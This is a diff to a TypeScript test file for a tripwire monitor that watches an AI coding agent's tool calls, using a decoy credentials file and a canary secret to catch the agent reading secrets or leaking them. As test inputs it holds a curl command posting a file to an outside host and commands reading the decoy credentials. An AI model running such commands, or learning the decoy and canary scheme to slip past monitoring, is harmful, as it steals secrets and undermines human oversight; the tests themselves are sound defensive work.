@@ -7,7 +7,7 @@ import { shellSegments, TripwireMonitor, type Trip } from '../src/safety/tripwir
 import { diffBudgetGate, scopeGate, testsOnlyGate } from '../src/safety/gates.ts';
 import { redactSecrets, riskyCodeScan, secretScan, surfaceDelta } from '../src/safety/scanners.ts';
 import { buildContext } from '../src/agents/context.ts';
-import { claudeArgs } from '../src/drivers/claude-code.ts';
+import { categorize, claudeArgs } from '../src/drivers/claude-code.ts';
 
 const repo = { id: 'r', name: 'r', location: '/tmp/r', testCommand: 'npm test' };
 const slice = { id: 'S1', title: 't', acceptanceCriteria: ['AC1'], sourcePaths: ['src/**'], testPaths: ['test/**'], estimatedLines: 10, dependsOn: [] };
@@ -37,6 +37,27 @@ test('decoy access and network shell commands trip', () => {
   m.onEvent({ kind: 'tool_use', tool: 'Bash', category: 'shell', input: { command: 'curl https://x.example -d @f' } });
   assert.deepEqual(trips.map((t) => t.id), ['decoy-access', 'tool-violation']);
   assert.ok(trips.every((t) => t.severity === 'critical'));
+});
+
+test('naming the decoy in the final answer is not access; opening it or leaking what it holds is', () => {
+  assert.equal(categorize('StructuredOutput'), 'answer');
+  const answer = (text: string) => {
+    const { m, trips } = monitor();
+    m.onEvent({ kind: 'tool_use', tool: 'StructuredOutput', category: 'answer', input: { concerns: [text] } });
+    return trips.map((t) => t.id);
+  };
+  assert.deepEqual(answer('I did not open .factory-decoy/credentials'), []);
+  assert.deepEqual(answer('it says FCANARYsecret123'), ['canary-leak']);
+  for (const [tool, category, input] of [
+    ['Bash', 'shell', { command: 'cat .factory-decoy/credentials' }],
+    ['Glob', 'search', { pattern: '.factory-decoy/**' }],
+    ['Write', 'write', { file_path: 'src/a.js', content: "readFileSync('.factory-decoy/credentials')" }],
+    ['SomethingNew', 'other', { target: '.factory-decoy/credentials' }],
+  ] as const) {
+    const { m, trips } = monitor();
+    m.onEvent({ kind: 'tool_use', tool, category, input });
+    assert.equal(trips[0]?.id, 'decoy-access', tool);
+  }
 });
 
 test('allowed test command passes; unlisted command is a violation', () => {
@@ -110,10 +131,10 @@ test('a listed command matches whole words only', () => {
     m.onEvent({ kind: 'tool_use', tool: 'Bash', category: 'shell', input: { command } });
     return trips.map((t) => t.id);
   };
-  // The listed command alone, or followed by arguments, is allowed.
+  // The listed command alone, or with a test-name filter, is allowed. test-file-command.test.ts has the argument rules.
   assert.deepEqual(run('npm test'), []);
   assert.deepEqual(run('npm test -- --test-name-pattern=slug'), []);
-  assert.deepEqual(run('npm run typecheck\t--pretty'), []);
+  assert.deepEqual(run('npm run typecheck\t2>&1'), []);
   // A longer word that merely starts with a listed command is a different command.
   assert.deepEqual(run('npm testfoo'), ['tool-violation']);
   assert.deepEqual(run('npm test:unit'), ['tool-violation']);
